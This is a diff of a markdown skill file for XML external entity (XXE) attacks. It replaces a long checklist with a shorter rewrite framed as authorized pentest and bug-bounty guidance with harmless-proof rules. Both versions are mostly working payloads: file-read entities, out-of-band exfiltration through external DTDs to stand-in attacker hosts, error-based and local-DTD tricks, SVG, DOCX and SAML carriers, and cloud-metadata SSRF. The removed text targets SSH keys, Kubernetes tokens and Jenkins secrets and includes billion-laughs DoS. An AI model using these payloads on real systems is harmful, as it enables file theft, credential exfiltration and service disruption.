@@ -1,6 +1,6 @@
 ---
 name: offensive-xxe
-description: "XML External Entity injection testing checklist: classic XXE, blind XXE (out-of-band), XXE via file upload (SVG/docx), XXE in SOAP/REST, error-based XXE, XInclude attacks, and XXE filter bypass. Use for web app XXE testing and bug bounty."
+description: "XML external entity injection for authorized testing: finding XML inputs (SOAP, content-type switching, SVG, DOCX/XLSX, SAML, RSS, build files), which parsers are still vulnerable by default (Java JAXP) and which only with unsafe flags (libxml2 NOENT/DTDLOAD, old .NET, lxml), in-band, out-of-band via external DTD, error-based including local-DTD repurposing for no-egress targets, XInclude, XSLT injection, GET-only SSRF through XXE, and UTF-16 encoding evasion. Tools: Burp Collaborator, dtd-finder, oxml_xxe, xxeserv. Proof uses a harmless file; DoS stays theoretical. Use when a target parses XML you can influence."
 ---
 
 ## Scope and safety (read first)
@@ -17,994 +17,161 @@ These techniques are for authorized testing only. Before acting on any step agai
 
 # SKILL: XML External Entity (XXE) Injection
 
-## Metadata
-- **Skill Name**: xxe
-- **Folder**: offensive-xxe
-- **Source**: https://github.com/SnailSploit/offensive-checklist/blob/main/xxe.md
+> **Proof file: `/etc/hostname` (Linux) or `C:\Windows\win.ini` (Windows).** Don't read `/etc/shadow`, SSH keys, shell history or application secrets to prove XXE; a harmless file shows the same impact. Entity-expansion DoS (billion laughs, quadratic blowup) is report-as-theoretical: don't send it unless the program explicitly allows DoS testing. Replace `OAST.example` with your Collaborator or interactsh host.
 
-## Description
-XML External Entity injection testing checklist: classic XXE, blind XXE (out-of-band), XXE via file upload (SVG/docx), XXE in SOAP/REST, error-based XXE, XInclude attacks, and XXE filter bypass. Use for web app XXE testing and bug bounty.
+## Quick workflow
 
-## Trigger Phrases
-Use this skill when the conversation involves any of:
-`XXE, XML external entity, blind XXE, out-of-band XXE, XXE file upload, SVG XXE, SOAP XXE, XInclude, entity bypass, XXE SSRF, XXE file read`
+1. **Find XML inputs:** SOAP and XML APIs, endpoints that also accept `Content-Type: application/xml` when they normally take JSON or form data, file uploads (SVG, DOCX/XLSX/PPTX, XML imports, RSS/Atom, GPX, KML), SAML, XSLT or XPath features, and office or PDF converters.
+2. **Check whether a DTD is processed:** add an internal entity (`<!DOCTYPE r [<!ENTITY t "probe123">]>` and `&t;` in a reflected field). If `probe123` comes back, entities are expanded.
+3. **Try an external entity** pointing at `/etc/hostname` (in-band), then at an OAST URL (out-of-band).
+4. **No reflection?** Use the out-of-band external-DTD technique, then error-based, then a local DTD if there's no egress.
+5. **Only a value is controllable?** Try XInclude.
+6. **Prove with the harmless file and stop.**
 
-## How to use this skill
+## Where XXE still lands
 
-Pick the sections that match the target and what you've found so far; this is a reference, not a script to run top to bottom. Track which checks you've done, and suggest next steps based on results.
+Most modern parsers are safe by default; XXE comes from old versions and from code that turns the protections off.
 
----
+| Stack | Vulnerable when |
+|---|---|
+| Java (`DocumentBuilderFactory`, `SAXParserFactory`, `XMLInputFactory`/StAX, `TransformerFactory`, `SchemaFactory`, `XMLReader`, many libraries built on them) | **By default**: JAXP parsers still resolve external entities unless the code sets `disallow-doctype-decl` or the equivalent features. No current JDK changed this. The most common XXE source. |
+| .NET | `XmlDocument` / `XmlTextReader` before .NET Framework 4.5.2, or code that sets an `XmlResolver` or `DtdProcessing.Parse`. `XmlReaderSettings` has defaulted to `DtdProcessing.Prohibit` since .NET 4.0. |
+| PHP (libxml2) | Code passes `LIBXML_NOENT` (enables entity substitution) or `LIBXML_DTDLOAD`. libxml2 hasn't loaded external entities by default since 2.9.0 (2012). Grep for `LIBXML_NOENT`: it's the vulnerable flag, despite its name. |
+| libxml2 (C, Ruby Nokogiri, others) | Only with `XML_PARSE_NOENT` / `NOENT` or `DTDLOAD` options. |
+| Python | `lxml` with `resolve_entities` enabled and network access allowed (check the version's defaults). Stdlib `xml.sax` has disabled external general entities by default since 3.7.1; `xml.etree` and `minidom` don't fetch external entities. |
+| Node.js | `libxmljs` with `noent: true`. Most pure-JS parsers don't support external entities. |
+| Go | `encoding/xml` doesn't support external entities. |
 
-## Full Methodology
+## In-band (reflected) XXE
 
-# XML External Entity (XXE) Injection
-
-## Shortcut
-
-- Find data entry points that you can use to submit XML data.
-- Determine whether the entry point is a candidate for a classic or blind XXE. The endpoint might be vulnerable to classic XXE if it returns the parsed XML data in the HTTP response. If the endpoint does not return results, it might still be vulnerable to blind XXE, and you should set up a callback listener for your tests.
-- Try out a few test payloads to see if the parser is improperly configured. In the case of classic XXE, you can check whether the parser is processing external entities. In the case of blind XXE, you can make the server send requests to your callback listener to see if you can trigger outbound interaction.
-- Try to exfiltrate a common system file, like /etc/hostname.
-- Stop there for the proof: a harmless file like /etc/hostname shows the impact. Don't pull credential stores, keys or history files (/etc/shadow, ~/.ssh, ~/.bash_history) unless the program explicitly allows it.
-- If you cannot exfiltrate the entire file with a simple XXE payload, try to use an alternative data exfiltration method.
-- See if you can launch an SSRF attack using the XXE.
-
-## Mechanisms
-
-XML External Entity (XXE) is a vulnerability that occurs when XML parsers process external entity references within XML documents. XXE attacks target applications that parse XML input and can lead to:
-
-- Disclosure of confidential files and data
-- Server-side request forgery (SSRF)
-- Denial of service attacks
-- Remote code execution in some cases
-
-```mermaid
-flowchart TD
-    A[XXE Vulnerability] --> B[File Disclosure]
-    A --> C[SSRF]
-    A --> D[Denial of Service]
-    A --> E[Remote Code Execution]
-
-    B -->|"Access to"| B1[System Files]
-    B -->|"Access to"| B2[Application Configs]
-    B -->|"Access to"| B3[Database Credentials]
-
-    C -->|"Access to"| C1[Internal Services]
-    C -->|"Access to"| C2[Cloud Metadata]
-    C -->|"Access to"| C3[External Resources]
-
-    D -->|"Via"| D1[Billion Laughs]
-    D -->|"Via"| D2[Quadratic Blowup]
-    D -->|"Via"| D3[External Resource DoS]
-
-    E -->|"Via"| E1[PHP Expect]
-    E -->|"Via"| E2[Java Deserialization]
+```xml
+<?xml version="1.0"?>
+<!DOCTYPE r [
+  <!ENTITY xxe SYSTEM "file:///etc/hostname">
+]>
+<r><name>&xxe;</name></r>
 ```
 
-XXE vulnerabilities arise from XML's Document Type Definition (DTD) feature, which allows defining entities that can reference external resources. When a vulnerable XML parser processes these entities, it retrieves and includes the external resources, potentially exposing sensitive information.
+The `DOCTYPE` must come before the root element, and its name should match the root element (some parsers don't care). Put `&xxe;` in a field the response reflects.
 
-In practice, full remote code execution rarely stems from XXE alone; it typically requires language-specific gadgets—such as PHP's `expect://` wrapper or Java deserialization sinks—which XXE merely helps reach.
+- **PHP:** `php://filter/convert.base64-encode/resource=/etc/hostname` returns the file base64-encoded, which avoids breaking the XML with `<` or `&` in the file.
+- **Java:** a `file:///` URL pointing at a directory returns a directory listing, which is useful for finding files without guessing.
 
-```mermaid
-sequenceDiagram
-    actor A as Attacker
-    participant C as Client
-    participant S as Server
-    participant X as XML Parser
-    participant FS as File System
+## Out-of-band (blind) XXE
 
-    A->>C: Craft malicious XML with XXE payload
-    C->>S: Submit XML document
-    S->>X: Pass XML for parsing
-    X->>FS: Resolve external entity reference
-    FS->>X: Return sensitive file content
-    X->>S: Include file content in parsed result
-    S->>C: Return response with sensitive data
-    C->>A: Attacker views sensitive data
+Parameter entities (`%name;`) can't be referenced inside a markup declaration in the internal subset, so the exfiltration chain has to live in an **external DTD** on a server you control.
+
+Payload sent to the target:
+
+```xml
+<?xml version="1.0"?>
+<!DOCTYPE r [
+  <!ENTITY % ext SYSTEM "http://OAST.example/x.dtd">
+  %ext;
+]>
+<r>1</r>
 ```
 
-Types of XXE attacks include:
+`x.dtd`, served with `python3 -m http.server` on your host:
 
-- **Classic XXE**: Direct extraction of data visible in responses
-- **Blind XXE**: No direct output, but data can be exfiltrated through out-of-band techniques
-- **Error-based XXE**: Leveraging error messages to extract data
-- **XInclude-based XXE**: Using XInclude when direct DTD access is restricted
-
-```mermaid
-flowchart LR
-    A[XXE Attack Types] --> B[Classic XXE]
-    A --> C[Blind XXE]
-    A --> D[Error-based XXE]
-    A --> E[XInclude-based XXE]
-
-    B -->|"Direct Output"| B1[Response contains file content]
-    C -->|"Out-of-Band"| C1[Data exfiltration via callbacks]
-    D -->|"Error Messages"| D1[Data in error output]
-    E -->|"XInclude"| E1[Alternative to DTD]
+```xml
+<!ENTITY % file SYSTEM "file:///etc/hostname">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://OAST.example/?d=%file;'>">
+%eval;
+%exfil;
 ```
 
-## Hunt
+A hit for `x.dtd` alone proves the parser fetches external DTDs (SSRF). The `?d=` hit carries the file. Files with newlines or `#`, `&` or `%` often break the URL; single-line files like `/etc/hostname` are reliable.
 
-### Finding XXE Vulnerabilities
+**Multi-line files over FTP (Java):** pointing the exfil entity at `ftp://OAST.example:2121/%file;` with an FTP server that logs everything (xxeserv, xxe-ftp-server) used to carry whole files. Recent JDKs reject CR/LF in FTP URLs, so this mostly works on old Java. Java 9 removed `netdoc:`, and modern JDKs don't support `gopher:`.
 
-#### Additional Discovery Methods
+## Error-based XXE
 
-- Convert content type from "application/json"/"application/x-www-form-urlencoded" to "application/xml"
-- Check file uploads that allow docx/xlsx/pdf/zip - unzip the package and add XML code into the XML files
-- Test SVG file uploads for XML injection
-- Check RSS feeds functionality for XML injection
-- Fuzz for /soap API endpoints
-- Test SSO integration points for XML injection in SAML requests/responses
+Make the parser put the file contents in an error message.
 
-#### Identify XML Injection Points
+**With an external DTD** (served as above):
 
-```mermaid
-flowchart TD
-    A[XML Injection Points] --> B[API Endpoints]
-    A --> C[File Uploads]
-    A --> D[Format Conversion]
-    A --> E[Legacy Interfaces]
-    A --> F[Hidden XML Parsers]
-    A --> G[Content-Type Conversion]
-
-    B --> B1[REST APIs]
-    B --> B2[GraphQL]
-
-    C --> C1[XML Files]
-    C --> C2[DOCX/XLSX]
-    C --> C3[SVG Images]
-    C --> C4[PDF Files]
-
-    D --> D1[JSON to XML]
-    D --> D2[CSV to XML]
-
-    E --> E1[SOAP]
-    E --> E2[XML-RPC]
-    E --> E3[SAML]
-
-    F --> F1[Hidden Parameters]
-    F --> F2[Legacy Code]
-
-    G --> G1[JSON endpoints accepting XML]
+```xml
+<!ENTITY % file SYSTEM "file:///etc/hostname">
+<!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>">
+%eval;
+%error;
 ```
 
-- **API Endpoints**: Look for endpoints accepting XML data
-- **File Uploads**: Features accepting XML-based files (DOCX, SVG, XML, etc.)
-- **Format Conversion**: Services converting to/from XML formats
-- **Legacy Interfaces**: SOAP web services, XML-RPC
-- **Hidden XML Parsers**: Look for parameters that might be processed as XML behind the scenes
-- **Content Type Conversion**: Endpoints that accept JSON but may process XML with proper Content-Type
+**With a local DTD (no egress needed).** Load a DTD that already exists on the target and redefine one of its parameter entities. Inside an external DTD file, a redefined entity *can* hold the nested declarations. Example using the DocBook DTD shipped on many GNOME-based Linux systems:
 
-#### Test Basic XXE Patterns
+```xml
+<?xml version="1.0"?>
+<!DOCTYPE r [
+  <!ENTITY % local_dtd SYSTEM "file:///usr/share/yelp/dtd/docbookx.dtd">
+  <!ENTITY % ISOamso '
+    <!ENTITY &#x25; file SYSTEM "file:///etc/hostname">
+    <!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; error SYSTEM &#x27;file:///nonexistent/&#x25;file;&#x27;>">
+    &#x25;eval;
+    &#x25;error;
+  '>
+  %local_dtd;
+]>
+<r>1</r>
+```
 
-For each potential injection point, test with simple payloads:
+Other systems ship other DTDs. GoSecure's **dtd-finder** lists usable local DTDs and the entities to redefine, and can scan a container image or file system for them. First confirm the DTD exists: an entity pointing at a missing file gives a different error than one pointing at an existing file.
 
-- **Classic XXE (file retrieval)**:
+## XInclude (when you control only a value)
 
-  ```xml
-  <?xml version="1.0" encoding="UTF-8"?>
-  <!DOCTYPE test [
-    <!ENTITY xxe SYSTEM "file:///etc/passwd">
-  ]>
-  <root>&xxe;</root>
-  ```
+If the server inserts your input into an XML document it builds itself, you can't add a `DOCTYPE`, but XInclude may still be processed:
 
-  or
+```xml
+<foo xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/hostname"><xi:fallback>xi-not-found</xi:fallback></xi:include></foo>
+```
 
-  ```xml
-  <!DOCTYPE ase [ <!ENTITY %test SYSTEM "http://sib.com/sib"> %test; ]>
-  <example>&test;</example>
-  ```
+If you see `xi-not-found`, XInclude is enabled but the path failed; seeing nothing at all usually means XInclude is off.
 
-- **Blind XXE (out-of-band detection)**:
+## File-format carriers
 
-  ```xml
-  <?xml version="1.0" encoding="UTF-8"?>
-  <!DOCTYPE test [
-    <!ENTITY % xxe SYSTEM "http://attacker-server.com/malicious.dtd">
-    %xxe;
-  ]>
-  <root>test</root>
-  ```
-
-- **XInclude attack** (when unable to define a DTD):
-  ```xml
-  <root xmlns:xi="http://www.w3.org/2001/XInclude">
-    <xi:include parse="text" href="file:///etc/passwd"/>
-  </root>
-  ```
-
-#### Billion Laughs Attack Steps
-
-Entity expansion is a denial-of-service attack. Don't send it to a live target unless the program explicitly allows DoS testing; otherwise show that DTDs and entities are processed (for example with a single harmless internal entity) and report expansion as a theoretical impact.
-
-1. Capture the request in your proxy tool
-2. Send it to repeater and convert body to XML format
-3. Check the Accept header and modify to Application/xml if needed
-4. Convert JSON to XML if no direct XML input is possible
-5. Insert the billion laughs payload between XML tags
-6. Keep expansion minimal (one or two levels) and only where DoS testing is allowed
-
-#### Check Alternative XML Formats
-
-- **SVG files**:
+- **SVG** (avatar and image uploads, often parsed by ImageMagick, librsvg, Batik or a headless browser):
 
   ```xml
   <?xml version="1.0" standalone="yes"?>
-  <!DOCTYPE test [
-    <!ENTITY xxe SYSTEM "file:///etc/hostname" >
-  ]>
-  <svg width="128px" height="128px" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1">
-    <text font-size="16" x="0" y="16">&xxe;</text>
-  </svg>
+  <!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/hostname">]>
+  <svg xmlns="http://www.w3.org/2000/svg" width="400" height="40"><text x="5" y="25">&xxe;</text></svg>
   ```
 
-  or
+  Check the rendered image or thumbnail for the hostname.
+- **DOCX/XLSX/PPTX:** unzip, then add the `DOCTYPE` and an entity reference to a part the server parses: `[Content_Types].xml`, `word/document.xml`, `xl/workbook.xml` or `xl/sharedStrings.xml`. Re-zip without changing the structure. `oxml_xxe` automates this. Try out-of-band first, because many importers parse a part but never show it.
+- **SAML:** base64-decode the `SAMLResponse`, insert the `DOCTYPE` **before** the root `<samlp:Response>` element, then re-encode (and URL-encode). Many SP libraries parse the XML before checking the signature, so this works even with an invalid signature. Out-of-band is usually the only channel.
+- **Build and CI files:** any XML you can place where a Java service parses it, such as a Jenkins `config.xml`, JUnit or coverage reports, or a `pom.xml`.
+- **Content-type switching:** resend a JSON body as XML with `Content-Type: application/xml`. Frameworks that bind both formats (JAX-RS, older Spring setups, ASP.NET Web API) may parse it.
 
-  ```xml
-  <?xml version="1.0" encoding="UTF-8"?>
-  <!DOCTYPE example [
-    <!ENTITY test SYSTEM "file:///etc/shadow">
-  ]>
-  <svg width="500" height="500">
-    <circle cx="50" cy="50" r="40" fill="blue" />
-    <text font-size="16" x="0" y="16">&test;</text>
-  </svg>
-  ```
+## XSLT injection
 
-- **DOCX/XLSX files**: Modify internal XML files (e.g., word/document.xml)
-- **SOAP messages**: Test XXE in SOAP envelope
+If the app applies a stylesheet you control:
 
-#### SAML 2.0 XXE Testing
+- Fingerprint the engine with `<xsl:value-of select="system-property('xsl:vendor')"/>`.
+- Read files with `document('file:///etc/hostname')`, or with `unparsed-text()` in XSLT 2.0+ (Saxon).
+- Extension functions can mean code execution: PHP's `php:function` when `registerPHPFunctions()` is on, and Java extension namespaces in Xalan or Saxon. Prove that with a harmless call (reading a system property), not a command.
 
-SAML assertions are prime XXE targets. Test both requests and responses:
+## SSRF through XXE
 
-**AuthnRequest XXE:**
+External entities give a GET-only SSRF with no custom headers. That reaches AWS IMDSv1 and unauthenticated internal HTTP services, but not header-gated metadata (IMDSv2, GCP, Azure). See `offensive-ssrf` for targets and the impact-proof rule.
 
-```xml
-<samlp:AuthnRequest
-  xmlns:samlp="urn:oasis:names:tc:SAML:2.0:protocol"
-  xmlns:saml="urn:oasis:names:tc:SAML:2.0:assertion"
-  ID="_xxe" Version="2.0" IssueInstant="2025-01-01T00:00:00Z">
-  <!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
-  <saml:Issuer>&xxe;</saml:Issuer>
-</samlp:AuthnRequest>
-```
+## Filter and WAF evasion
 
-**Response Assertion XXE:**
+XML keywords are case-sensitive, so case tricks don't work. Ones that do:
 
-```xml
-<samlp:Response xmlns:samlp="urn:oasis:names:tc:SAML:2.0:protocol">
-  <!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://attacker.example/exfil">]>
-  <saml:Assertion>
-    <saml:AttributeValue>&xxe;</saml:AttributeValue>
-  </saml:Assertion>
-</samlp:Response>
-```
+- **Re-encode the whole document** as UTF-16 (`iconv -f UTF-8 -t UTF-16BE`, with a matching `encoding` declaration or BOM). Filters that search for `<!ENTITY` as ASCII miss it. Some parsers also accept UTF-7.
+- Use `PUBLIC "x" "http://..."` instead of `SYSTEM`.
+- Move the payload into an external DTD so that the request contains only one parameter-entity reference.
+- XInclude instead of entities.
 
-**Encrypted Assertion XXE (Response Wrapping):**
+## Tools
 
-```xml
-<!-- Inject XXE before encryption, Service Provider decrypts and processes -->
-<saml:EncryptedAssertion>
-  <!DOCTYPE root [<!ENTITY % dtd SYSTEM "http://attacker.example/evil.dtd"> %dtd;]>
-  <EncryptedData>...</EncryptedData>
-</saml:EncryptedAssertion>
-```
+- **Burp Scanner** and Collaborator for detection and out-of-band hits.
+- **dtd-finder** (GoSecure) for local DTDs.
+- **oxml_xxe** for office files.
+- **xxeserv** / **xxe-ftp-server** for FTP out-of-band capture on old Java.
+- **XXEinjector** for automated out-of-band and error-based exploitation; read its options first, because its enumeration modes request many files.
 
-#### E-book Format Exploitation (EPUB)
+## Reporting and fix
 
-EPUB files are ZIP archives containing XML. Target library management systems and e-reader apps:
-
-```xml
-<!-- content.opf inside EPUB -->
-<?xml version="1.0"?>
-<!DOCTYPE package [
-  <!ENTITY xxe SYSTEM "file:///etc/passwd">
-]>
-<package xmlns="http://www.idpf.org/2007/opf" version="3.0">
-  <metadata>
-    <dc:title>&xxe;</dc:title>
-  </metadata>
-</package>
-```
-
-**Attack workflow:**
-
-1. Create legitimate EPUB file
-2. Extract contents (it's a ZIP)
-3. Inject XXE into `META-INF/container.xml` or `content.opf`
-4. Re-zip and upload to target (library systems, e-commerce platforms)
-
-#### Apple Universal Links XXE
-
-iOS deep linking configuration files:
-
-```xml
-<!-- apple-app-site-association generated from XML -->
-<?xml version="1.0"?>
-<!DOCTYPE config [
-  <!ENTITY xxe SYSTEM "file:///var/mobile/Containers/Data/Application/config.plist">
-]>
-<config>
-  <applinks>&xxe;</applinks>
-</config>
-```
-
-### Advanced XXE Hunting
-
-#### Parameter Entity Testing
-
-```xml
-<?xml version="1.0"?>
-<!DOCTYPE data [
-  <!ENTITY % file SYSTEM "file:///etc/passwd">
-  <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://attacker.example/?x=%file;'>">
-  %eval;
-  %exfil;
-]>
-<data>test</data>
-```
-
-#### Error-Based XXE
-
-```xml
-<?xml version="1.0"?>
-<!DOCTYPE data [
-  <!ENTITY % file SYSTEM "file:///etc/passwd">
-  <!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>">
-  %eval;
-  %error;
-]>
-<data>test</data>
-```
-
-#### XXE via Content-Type Manipulation
-
-Try changing Content-Type header from:
-
-```
-Content-Type: application/json
-```
-
-to:
-
-```
-Content-Type: application/xml
-```
-
-or:
-
-```
-Content-Type: text/xml
-```
-
-## Chaining and Escalation
-
-### Cloud-Native & Kubernetes XXE
-
-#### Kubernetes Admission Webhook XXE
-
-ValidatingWebhookConfiguration and MutatingWebhookConfiguration receive XML-formatted requests:
-
-```yaml
-# Vulnerable admission webhook
-apiVersion: v1
-kind: Pod
-metadata:
-  name: evil-pod
-  annotations:
-    # Webhook receives and parses this XML
-    config: |
-      <?xml version="1.0"?>
-      <!DOCTYPE root [
-        <!ENTITY xxe SYSTEM "file:///var/run/secrets/kubernetes.io/serviceaccount/token">
-      ]>
-      <config>&xxe;</config>
-```
-
-**Exploitation flow:**
-
-```bash
-# 1. Create pod with XXE payload in annotation
-kubectl apply -f evil-pod.yaml
-
-# 2. Admission webhook receives XML, processes with vulnerable parser
-# 3. Service account token exfiltrated
-
-# 4. Use token for privilege escalation
-curl -k https://kubernetes.default.svc/api/v1/namespaces/default/pods \
-  -H "Authorization: Bearer $(cat token)"
-```
-
-**ConfigMap XXE:**
-
-```yaml
-apiVersion: v1
-kind: ConfigMap
-metadata:
-  name: xxe-config
-data:
-  config.xml: |
-    <?xml version="1.0"?>
-    <!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/kubernetes/manifests/kube-apiserver.yaml">]>
-    <config>&xxe;</config>
-```
-
-#### CI/CD Pipeline XXE
-
-**Jenkins XML Config Parsing:**
-
-```xml
-<!-- config.xml for Jenkins job -->
-<?xml version="1.0"?>
-<!DOCTYPE project [
-  <!ENTITY xxe SYSTEM "file:///var/jenkins_home/secrets/master.key">
-]>
-<project>
-  <description>&xxe;</description>
-</project>
-```
-
-**GitLab CI Artifact Processing:**
-
-```yaml
-# .gitlab-ci.yml
-test:
-  script:
-    - echo '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/gitlab-runner/config.toml">]><root>&xxe;</root>' > report.xml
-  artifacts:
-    reports:
-      junit: report.xml # Parsed by GitLab
-```
-
-**GitHub Actions Workflow:**
-
-```yaml
-# Vulnerable action that processes XML artifacts
-- name: Parse XML Report
-  uses: vulnerable/xml-parser@v1
-  with:
-    xml-file: |
-      <?xml version="1.0"?>
-      <!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///home/runner/.ssh/id_rsa">]>
-      <testsuites>&xxe;</testsuites>
-```
-
-**Maven/Gradle Dependency Confusion:**
-
-```xml
-<!-- malicious pom.xml in supply chain -->
-<?xml version="1.0"?>
-<!DOCTYPE project [
-  <!ENTITY xxe SYSTEM "http://attacker.example/exfil?data=">
-]>
-<project>
-  <modelVersion>4.0.0</modelVersion>
-  <name>&xxe;</name>
-</project>
-```
-
-### Parser Misconfigurations
-
-- **DTD Processing Enabled**: XML parsers with DTD processing enabled
-- **External Entity Resolution**: Parsers allowing external entity references
-- **XInclude Support**: Enabled processing of XInclude statements
-- **Missing Entity Validation**: No validation of entity expansion
-
-### File Disclosure via XXE
-
-- **Local File Access**: Reading sensitive system files
-  - `/etc/passwd` (Unix user information)
-  - `/etc/shadow` (password hashes on Linux)
-  - `C:\Windows\system32\drivers\etc\hosts` (Windows hosts file)
-  - Application configuration files
-  - Source code files
-  - Database credentials
-
-### SSRF via XXE
-
-```mermaid
-sequenceDiagram
-    actor A as Attacker
-    participant S as Vulnerable Server
-    participant I as Internal Service
-    participant C as Cloud Metadata
-
-    A->>S: Submit XXE payload targeting internal service
-    S->>I: Make request to internal service
-    I->>S: Return internal service response
-    S->>A: Return parsed result with internal data
-
-    A->>S: Submit XXE payload targeting cloud metadata
-    S->>C: Request cloud metadata (169.254.169.254)
-    C->>S: Return sensitive cloud information
-    S->>A: Return parsed result with cloud data
-```
-
-- **Internal Network Access**: Scanning internal systems
-- **Cloud Metadata Access**: Accessing metadata services
-
-  **AWS IMDSv2** (Token-based, harder via XXE):
-
-  ```xml
-  <!-- IMDSv1 still works in legacy environments -->
-  <!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/iam/security-credentials/role-name">]>
-
-  <!-- IMDSv2 requires PUT request for token first -->
-  <!-- Most XML parsers can't make PUT requests, limiting XXE exploitation -->
-  ```
-
-  **Azure Instance Metadata**:
-
-  ```xml
-  <!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/metadata/instance?api-version=2021-02-01">]>
-  <!-- Requires Metadata: true header, may fail in XXE -->
-  ```
-
-  **GCP Metadata v2 (2024+)**:
-
-  ```xml
-  <!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token">]>
-  <!-- Now requires Metadata-Flavor: Google header -->
-  <!-- Classic XXE can't set custom headers, use SSRF chain -->
-  ```
-
-  **Workarounds for header-protected metadata:**
-
-  ```xml
-  <!-- Use jar:// protocol (Java) to bypass some restrictions -->
-  <!DOCTYPE foo [<!ENTITY xxe SYSTEM "jar:http://metadata.google.internal!/computeMetadata/v1/instance/hostname">]>
-
-  <!-- Or chain with open redirect on same domain -->
-  <!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://vulnerable-app.com/redirect?url=http://169.254.169.254/latest/meta-data/">]>
-  ```
-
-### Denial of Service
-
-Reference only: don't send these to live targets unless the program explicitly allows DoS testing.
-
-- **Billion Laughs Attack**: Exponential entity expansion
-
-  ```xml
-  <!DOCTYPE data [
-    <!ENTITY lol "lol">
-    <!ENTITY lol1 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">
-    <!ENTITY lol2 "&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;">
-    <!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">
-  ]>
-  <data>&lol3;</data>
-  ```
-
-- **Quadratic Blowup Attack**: Large string repeating
-
-  ```xml
-  <!DOCTYPE data [
-    <!ENTITY a "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa">
-  ]>
-  <data>&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;</data>
-  ```
-
-- **External Resource DoS**: Loading large or never-ending external resources
-
-## Bypass Techniques
-
-### Filter Evasion Techniques
-
-- **Case Variation**:
-
-  ```xml
-  <!docTypE test [ <!ENTity xxe SYSTEM "file:///etc/passwd"> ]>
-  ```
-
-- **Alternative Protocol Schemes**:
-
-  ```
-  file:///
-  php://filter/convert.base64-encode/resource=
-  gopher://
-  jar://
-  netdoc://
-  ```
-
-- **URL Encoding**:
-  ```xml
-  <!DOCTYPE test [ <!ENTITY xxe SYSTEM "file:%2F%2F%2Fetc%2Fpasswd"> ]>
-  ```
-
-### XXE in CDATA Sections
-
-```xml
-<![CDATA[<!DOCTYPE data [
-<!ENTITY % file SYSTEM "file:///etc/passwd">
-<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://attacker.example/?x=%file;'>">
-%eval;
-%exfil;
-]>]]>
-```
-
-### XXE via XML Namespace
-
-```xml
-<ns1:root xmlns:ns1="http://example.com">
-  <ns1:data xmlns:ns1="http://example.com" xmlns:xi="http://www.w3.org/2001/XInclude">
-    <xi:include parse="text" href="file:///etc/passwd"/>
-  </ns1:data>
-</ns1:root>
-```
-
-### PHP Wrapper inside XXE
-
-```xml
-<!DOCTYPE replace [<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=index.php"> ]>
-<contacts>
-  <contact>
-    <name>Jean &xxe; Dupont</name>
-    <phone>00 11 22 33 44</phone>
-    <address>42 rue du CTF</address>
-    <zipcode>75000</zipcode>
-    <city>Paris</city>
-  </contact>
-</contacts>
-```
-
-```xml
-<?xml version="1.0" encoding="ISO-8859-1"?>
-<!DOCTYPE foo [
-<!ELEMENT foo ANY >
-<!ENTITY % xxe SYSTEM "php://filter/convert.base64-encode/resource=http://10.0.0.3" >
-]>
-<foo>&xxe;</foo>
-```
-
-## Methodologies
-
-### Tools
-
-#### XXE Detection and Exploitation Tools
-
-- **OWASP ZAP**: XML External Entity scanner
-- **Burp Suite Pro**: XXE scanner extension
-- **XXEinjector**: Automated XXE testing tool
-- **XXE-FTP**: Out-of-band XXE exploitation framework
-- **dtd.gen**: DTD generator for XXE exfiltration
-- **oxml_sec**: Tool for testing XXE in OOXML files (docx, xlsx, pptx)
-- **Burp Suite Pro 2025.2+ (“Burp AI”)**: automatically chains scanner-found XXE with out-of-band callbacks for quicker triage.
-- **Semgrep rules (java-xxe, python-xxe)**: static analysis that flags un-hardened XML parser usage.
-
-#### Setup Tools for Out-of-Band Testing
-
-- **Interactsh**: Interaction collection server
-- **Burp Collaborator**: For out-of-band data detection
-- **XSS Hunter**: Can be repurposed for XXE callbacks
-- **SimpleHTTPServer**: Quick Python HTTP server setup
-
-### Testing Methodologies
-
-```mermaid
-flowchart TD
-    A[XXE Testing Methodology] --> B[Identify XML Processing Points]
-    B --> C[Setup Out-of-Band Detection]
-    C --> D[Test Basic XXE Payloads]
-    D --> E[Analyze Results]
-    E --> F[Exploit Vulnerability]
-    F --> G[Expand Attack]
-
-    B --> B1[API Endpoints]
-    B --> B2[File Uploads]
-    B --> B3[SOAP/Legacy Interfaces]
-
-    C --> C1[Burp Collaborator]
-    C --> C2[Custom HTTP Server]
-    C --> C3[Interactsh]
-
-    D --> D1[Classic XXE]
-    D --> D2[Blind XXE]
-    D --> D3[Error-based XXE]
-    D --> D4[XInclude Attack]
-
-    E --> E1[Direct Data Exposure]
-    E --> E2[HTTP Callbacks]
-    E --> E3[Error Messages]
-
-    F --> F1[Local File Reading]
-    F --> F2[SSRF]
-    F --> F3[Advanced Exfiltration]
-
-    G --> G1[Sensitive Data]
-    G --> G2[Internal Network]
-    G --> G3[RCE Attempt]
-```
-
-#### Basic Testing Process
-
-1. **Identify XML Processing**: Locate endpoints accepting XML input
